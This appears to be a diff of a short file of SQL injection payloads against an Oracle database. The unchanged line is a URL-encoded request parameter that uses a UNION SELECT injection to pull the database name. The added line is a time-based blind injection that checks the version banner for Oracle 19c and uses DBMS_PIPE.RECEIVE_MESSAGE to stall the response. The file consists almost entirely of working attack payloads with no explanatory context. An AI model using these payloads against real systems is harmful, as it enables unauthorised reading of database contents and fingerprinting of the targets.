@@ -1,1 +1,4 @@
 data={"sysCode":"('X')+UNION+SELECT+(SELECT+SYS_CONTEXT('USERENV','DB_NAME')+FROM+dual),1,1+FROM+vhr_org+vhr,user_role+u+WHERE+1=1"}&isSecurity=0
+
+
+=(CASE WHEN ((select banner from v$version)='Oracle Database 19c Enterprise Edition Release 19.0.0.0.0 - Production') THEN DBMS_PIPE.RECEIVE_MESSAGE('a',5) ELSE 2 END)
